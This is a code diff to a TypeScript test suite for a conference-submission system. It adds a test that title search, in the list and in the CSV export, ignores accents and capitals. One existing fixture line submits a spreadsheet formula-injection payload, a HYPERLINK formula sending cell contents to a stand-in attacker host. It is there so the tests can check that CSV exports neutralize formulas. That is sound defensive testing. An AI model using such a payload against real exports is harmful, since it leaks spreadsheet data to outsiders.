@@ -657,6 +657,7 @@ describe("profiles, checks, and closing", () => {
 });
 
 describe("chairs: lists, exports and phases", () => {
+  const ACCENTED = "Leitura para ecrãs cansados";
   let chairCookie: string;
   beforeAll(async () => {
     chairCookie = await person("the-chair@example.org", "The Chair");
@@ -670,6 +671,10 @@ describe("chairs: lists, exports and phases", () => {
     let s = await draft(owner);
     s = await fill(owner, s, '=HYPERLINK("https://evil.example/?"&A1,"click")');
     await submit(owner, s);
+    // A second proposal of theirs, with accents in its title: what the search is tried on.
+    let accented = await draft(owner);
+    accented = await fill(owner, accented, ACCENTED);
+    await submit(owner, accented);
   });
 
   it("exports CSV with formula injection neutralized, a BOM, and an audit row", async () => {
@@ -691,6 +696,32 @@ describe("chairs: lists, exports and phases", () => {
       headers: { cookie: chairCookie },
     });
     expect(await contribs.text()).toContain("csv-owner@example.org");
+  });
+
+  it("finds a title whatever its accents and capitals, in the list and in the export", async () => {
+    // The user tests of 2026-12-04, problem 9: "ecras" did not find "ecrãs".
+    const title = ACCENTED;
+    const found = async (q: string) => {
+      const res = await call(
+        t.public,
+        "GET",
+        `/api/conferences/${slug}/submissions?q=${encodeURIComponent(q)}`,
+        { cookie: chairCookie },
+      );
+      expect(res.status).toBe(200);
+      return (res.json.items as { title: string }[]).map((i) => i.title);
+    };
+    for (const q of ["ecras", "ECRAS", "ecrãs", "Ecrás", "leitura para ecras", "LEITURA"]) {
+      expect(await found(q), q).toEqual([title]);
+    }
+    // Another word is still another word.
+    expect(await found("ecran")).toEqual([]);
+    const csv = await t.public.request(`/api/conferences/${slug}/submissions.csv?q=ECRAS`, {
+      headers: { cookie: chairCookie },
+    });
+    const text = await csv.text();
+    expect(text).toContain(title);
+    expect(text).not.toContain("HYPERLINK");
   });
 
   it("refuses CSV to cloud (tier M) agents, and title search to tier M", async () => {
